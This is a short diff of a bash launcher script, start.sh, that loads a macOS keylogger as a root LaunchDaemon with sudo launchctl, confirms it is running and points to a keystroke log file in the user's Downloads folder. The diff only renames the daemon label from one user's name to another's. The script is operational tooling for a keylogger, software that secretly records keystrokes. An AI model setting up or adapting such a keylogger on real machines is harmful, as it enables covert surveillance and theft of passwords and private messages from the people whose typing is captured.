@@ -1,7 +1,7 @@
 #!/usr/bin/env bash
 # start.sh — start the keylogger daemon
 set -euo pipefail
-PLIST=/Library/LaunchDaemons/com.ollie.keylog.plist
+PLIST=/Library/LaunchDaemons/com.sudorayen.keylog.plist
 BIN=/usr/local/bin/keylog
 
 if [ ! -f "$PLIST" ]; then
@@ -14,10 +14,10 @@ if [ ! -x "$BIN" ]; then
 fi
 
 echo "[*] loading daemon..."
-sudo launchctl load "$PLIST" 2>/dev/null || sudo launchctl start com.ollie.keylog
+sudo launchctl load "$PLIST" 2>/dev/null || sudo launchctl start com.sudorayen.keylog
 sleep 0.5
 
-if sudo launchctl list | grep -q com.ollie.keylog; then
+if sudo launchctl list | grep -q com.sudorayen.keylog; then
     echo "[+] running. logs -> $HOME/Downloads/keylog.log"
     echo "    watch: tail -f $HOME/Downloads/keylog.log"
 else
